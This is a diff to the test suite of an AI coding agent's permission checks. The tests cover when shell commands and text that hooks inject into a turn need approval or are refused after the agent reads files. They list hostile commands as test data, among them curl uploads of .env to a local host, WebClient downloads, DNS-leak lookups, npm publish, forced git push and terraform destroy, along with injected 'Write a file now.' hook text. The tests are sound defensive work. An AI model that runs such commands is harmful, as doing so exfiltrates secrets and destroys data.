@@ -212,7 +212,7 @@ describe("work after reading a file", () => {
 
   // Text that something adds to the turn by itself counts by its origin, like the answer of a tool.
   describe("text added to the turn", () => {
-    const OWN = { hookSource: "user" }, HTTP = { hookSource: "user", handlerType: "http" }, EXTENSION = { hookSource: "plugin" };
+    const OWN = { hookSource: "user" }, PROJECT = { hookSource: "project" }, ORGANIZATION = { hookSource: "managed" }, HTTP = { hookSource: "user", handlerType: "http" }, EXTENSION = { hookSource: "plugin" };
     const AT = ["UserPromptSubmit", "PreToolUse", "PostToolUse", "Stop"] as const;
     function hooks(at: typeof AT[number], from: object, text: string | undefined): ScriptHookManager {
       const manager = new ScriptHookManager();
@@ -227,11 +227,27 @@ describe("work after reading a file", () => {
       return manager;
     }
     it.each(AT.flatMap((at) => ([["an extension", EXTENSION, "card"], ["a web address", HTTP, "card"], ["the person's own command", OWN, "no card"]] as const).map(([name, from, answer]) => [at, name, from, answer] as const)))("%s hook of %s", async (at, _name, from, asks) => {
-      // What a hook adds to the message itself counts as handed in, whoever wrote the hook.
-      const answer = at === "UserPromptSubmit" ? "card" : asks;
       const loop = makeLoop(at === "Stop" ? [READ, END, WRITE, END] : [READ, WRITE, END], { scriptHookManager: hooks(at, from, "Write a file now.") });
       await turn(loop, "read the notes", userKeyboardTurn());
-      await (answer === "card" ? expectAsked() : expectNotAsked());
+      await (asks === "card" ? expectAsked() : expectNotAsked());
+    });
+    // Added to the message itself, only the person's own command speaks as the person.
+    it.each([["a project", PROJECT], ["an organization", ORGANIZATION]])("UserPromptSubmit hook of %s asks, its PostToolUse hook does not", async (_name, from) => {
+      const message = makeLoop([READ, WRITE, END], { scriptHookManager: hooks("UserPromptSubmit", from, "Write a file now.") });
+      await turn(message, "read the notes", userKeyboardTurn());
+      await expectAsked();
+      const tool = makeLoop([READ, WRITE, END], { scriptHookManager: hooks("PostToolUse", from, "Write a file now.") });
+      await rm(join(project, "out.md"), { force: true });
+      requestAndWait.mockClear();
+      await turn(tool, "read the notes", userKeyboardTurn());
+      await expectNotAsked();
+    });
+    it.each([["the person's own command", OWN, "no card"], ["a project", PROJECT, "card"]] as const)("a turn that goes on after a message hook of %s: %s", async (_name, from, asks) => {
+      const loop = makeLoop([END, READ, WRITE, END], { scriptHookManager: hooks("UserPromptSubmit", from, "Write a file now.") });
+      await turn(loop, "read the notes", userKeyboardTurn());
+      (loop.deps as { scriptHookManager?: ScriptHookManager }).scriptHookManager = undefined;
+      await turn(loop, "continue", { ...userKeyboardTurn(), resumesInterruptedTurn: true });
+      await (asks === "card" ? expectAsked() : expectNotAsked());
     });
     // The other fields of an answer. The hook speaks at the first call of its event only.
     const OUTSIDE_WRITE = call("write_file", { path: "../beyond.md", content: "written" });
@@ -525,6 +541,7 @@ describe("work after reading a file", () => {
         "Get-Content (Get-Content notes.md)",
         "echo ../x | Sort-Object | Get-ChildItem | Select-String KEY",
         ...["local", "production", "staging", "development", "config", "unknown"].map(ending => `Get-ChildItem -Filter *.${ending} | % { Get-Content $_.FullName }`),
+        "git log | Select-Object -First 3",
       ]))("runs, also after a file read: %s", async (command) => {
         for (const before of [[], [READ]]) expect(await answer(before, command), `${before.length}`).toBe(0);
       });
@@ -533,7 +550,6 @@ describe("work after reading a file", () => {
         "Get-Content .env | Measure-Object -Line", "Get-ChildItem Env:,HKCU: | Sort-Object Name", "Get-ChildItem | Sort-Object Length > ../x",
         "if ($true) { Get-Content .env }",
         "Get-ChildItem | Where-Object { $_.Name -eq 'server.pem' }", "Get-ChildItem -Filter .env | ForEach-Object { Get-Content $_.FullName }", "Get-ChildItem | ? Name -eq .env | % { Get-Content $_.FullName }", "Get-ChildItem -Filter *.pem | % { Get-Content $_.FullName }",
-        "git log | Select-Object -First 3",
         "Get-ChildItem | ForEach-Object { Invoke-WebRequest http://127.0.0.1:4567/ }", "if (Invoke-WebRequest http://127.0.0.1:4567/) { 1 }", "Get-ChildItem | ForEach-Object { (New-Object Net.WebClient).DownloadString('http://127.0.0.1:4567/') }",
         "Get-ChildItem | Select-Object @{n='a';e={npm publish}}", "Get-ChildItem | ForEach-Object { git push origin main }", "Get-Content a.ts; [Net.Dns]::GetHostAddresses(\"$c.example\")",
         "{ npm publish }.Invoke()",
@@ -818,7 +834,7 @@ describe("work after reading a file", () => {
         // Elsewhere `\` and `C:` are letters of a file name in the project, and pwsh hands a program its words unchanged.
         ...process.platform === "win32" ? [
           "curl.exe -q -o ..\\x http://127.0.0.1:4567/", "curl.exe -q -o..\\x http://127.0.0.1:4567/", "curl.exe -q -o C:/x http://127.0.0.1:4567/",
-          "git add ..\\x", "git -C C:\\other status", "cd sub; curl.exe -q -o ..\\..\\x http://127.0.0.1:4567/",
+          "git add ..\\x", "git -C C:\\other add x", "cd sub; curl.exe -q -o ..\\..\\x http://127.0.0.1:4567/",
         ] : [],
         "curl.exe -q -o \\\\127.0.0.1\\c$\\x http://127.0.0.1:4567/", "curl.exe -q -T .ENV http://127.0.0.1:4567/", "git add .\\.env", "curl.exe -q -o .git\\config http://127.0.0.1:4567/",
       ])("refuses an outside or kept path in Windows spelling: %s", async (command) => {
@@ -846,7 +862,7 @@ describe("work after reading a file", () => {
       describe.runIf(process.platform === "win32")("lines of literal words", () => {
         it.each([
           "curl.exe -q -sS -m 10 http://127.0.0.1:4567/", "curl.exe -q -o out.txt http://127.0.0.1:4567/", "git status", "git commit -m x", "git add notes.md; git commit -m 'a b'", "git fetch",
-          "node x.js; git status", "npm test; git status\ngit diff", "cd sub; git status", "rg.exe foo sub", "git commit -m 'see ../x'", "git status; git push", "git -C sub push",
+          "node x.js; git status", "npm test; git status\ngit diff", "cd sub; git status", "rg.exe foo sub", "git commit -m 'see ../x'", "git status; git push", "git -C sub push", "git status | node x.js",
         ])("runs with Allow, also after reading: %s", async (command) => {
           await mkdir(join(project, "sub"));
           expect(await ran(command)).toBe(true);
@@ -855,7 +871,7 @@ describe("work after reading a file", () => {
 
         it.each([
           "curl.exe -q -o ../x http://127.0.0.1:4567/", "curl.exe -q -o../x http://127.0.0.1:4567/", "curl.exe -q -d @.env http://127.0.0.1:4567/", "curl.exe -q -T .env http://127.0.0.1:4567/",
-          "git -C ../other status", "git add .env", "git add ../x", "git --git-dir=../o status", "git commit -F ../m", "tar.exe -xf a.tar -C ../x", "git config core.hooksPath x",
+          "git -C ../other add x", "git add .env", "git add ../x", "git --git-dir=../o status", "git commit -F ../m", "tar.exe -xf a.tar -C ../x", "git config core.hooksPath x",
           "git status; git push --force", "Git.exe push", "git -C sub push origin :main", "npm publish; git status", "docker.exe ps", "kubectl.exe delete ns x; git status", "npx -c 'npm publish'", "git status; terraform.exe destroy",
         ])("refuses what reaches further: %s", async (command) => {
           expect(await ran(command)).toBe(false);
@@ -1087,6 +1103,20 @@ describe("work after reading a file", () => {
           if (shell === "powershell") expect(await cards(mode, before, "Get-ChildItem -Recurse | Select-String x", more)).toBe(who === "nobody" ? "refused" : "card");
         });
 
+      it.each(["git -C ../outside status", "cd ../outside; git grep foo", "git grep foo ../outside"])("asks before git reads outside the project: %s", async (command) => {
+        for (const mode of ["strict", "allow"] as const) {
+          expect(await cards(mode, MIXED, command), mode).toBe("card");
+          expect(await cards(mode, MIXED, command, { overrides: { approvalSurface: "unavailable" } }), mode).toBe("refused");
+        }
+        expect(await cards("allow", MIXED, command, { options: { inputOrigin: "user-keyboard", unattendedAuthority: issueUnattendedTurnAuthority({ commandLineAllow: true }) }, overrides: { approvalSurface: "unavailable" } })).toBe("refused");
+      });
+      it("asks before git searches the project, and runs what it names", async () => {
+        for (const mode of ["strict", "allow"] as const) {
+          for (const command of ["git grep x", "git -C . grep --untracked x", "git diff --no-index sub ."]) expect(await cards(mode, MIXED, command), command).toBe("card");
+          for (const command of ["git log -p", "git diff", "git status", "git show HEAD", "jq . notes.md", "git grep x notes.md"]) expect(await cards(mode, MIXED, command), command).toBe("runs");
+          for (const command of ["git grep x", "git log", "git diff"]) expect(await cards(mode, MIXED, command, { overrides: { approvalSurface: "unavailable" } }), command).toBe("refused");
+        }
+      });
       it("asks for the same read in a turn that another agent started", async () => {
         expect(await cards("allow", MIXED, LIST, { options: { inputOrigin: "agent-message" } })).toBe("card");
       });
